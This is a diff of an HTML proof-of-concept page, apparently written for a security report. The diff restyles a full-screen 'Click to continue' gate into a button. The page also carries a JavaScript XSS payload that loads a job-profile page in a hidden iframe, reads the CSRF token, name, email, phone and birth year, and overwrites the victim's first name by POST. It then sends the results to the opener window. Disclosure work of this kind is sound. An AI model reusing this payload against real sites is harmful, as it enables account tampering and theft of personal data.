@@ -16,8 +16,8 @@
   table { width:100%; border-collapse:collapse; }
   th { text-align:left; font-weight:500; color:var(--muted); width:170px; padding:10px 0; border-bottom:1px solid var(--line); vertical-align:top; }
   td { padding:10px 0; border-bottom:1px solid var(--line); font:14px/1.5 ui-monospace,SFMono-Regular,Menlo,Consolas,monospace; word-break:break-all; }
-  .gate { display:none; position:fixed; inset:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; }
-  .gate div { font-size:15px; color:var(--muted); }
+  .gate { display:none; position:fixed; inset:0; width:100%; height:100%; padding:0; border:0; background:#fff; align-items:center; justify-content:center; cursor:pointer; z-index:10; font:inherit; color:var(--muted); appearance:none; }
+  .gate .gate-text { font-size:15px; color:var(--muted); }
   [hidden] { display:none !important; }
 </style>
 </head>
@@ -40,7 +40,7 @@
   </section>
 </div>
 
-<div id="gate" class="gate"><div>Click to continue</div></div>
+<button id="gate" class="gate" type="button"><span class="gate-text">Click to continue</span></button>
 
 <script>
   window.POC_PAYLOAD = `javascript:(async()=>{function mf(){var f=document.createElement('iframe');f.src='/job/profile/your-cv/personal-details?t='+Date.now();f.style.display='none';(document.body||document.documentElement).appendChild(f);return f;}async function rf(f){for(var i=0;i<40;i++){await new Promise(r=>setTimeout(r,500));try{var d=f.contentDocument;if(d&&d.getElementsByName('firstName')[0]){var g=function(n){var el=d.getElementsByName(n)[0];return el?el.value:null;};return{csrfToken:g('csrfToken'),firstName:g('firstName'),lastName:g('lastName'),headline:g('headline'),birthYear:g('birthYear'),email:g('email'),phone:g('phone')};}}catch(e){}}return null;}async function post(v){var b=new URLSearchParams(v);var r=await fetch('/job/profile/your-cv/personal-details.data',{method:'POST',credentials:'include',headers:{'Content-Type':'application/x-www-form-urlencoded'},body:b.toString()});return r.status;}var b1=await rf(mf());if(!b1){alert('IFRAME_FAIL');return;}var before={csrfToken:b1.csrfToken,firstName:b1.firstName,lastName:b1.lastName,headline:b1.headline,birthYear:b1.birthYear,email:b1.email,phone:b1.phone};var s1=await post(Object.assign({},before,{firstName:'Xss-pwned-by-pavan'}));var b2=await rf(mf());var after=b2?b2.firstName:null;var res={before:before.firstName,post1:s1,after:after,tokenLen:before.csrfToken?before.csrfToken.length:null,othersPreserved:!!(b2&&b2.lastName===before.lastName&&b2.headline===before.headline&&b2.email===before.email)};var w=window.opener||top.opener;if(w){w.postMessage({type:'INTEGRITY',data:res},'*');}top.document.documentElement.setAttribute('data-finn-poc','integrity');})();//`;
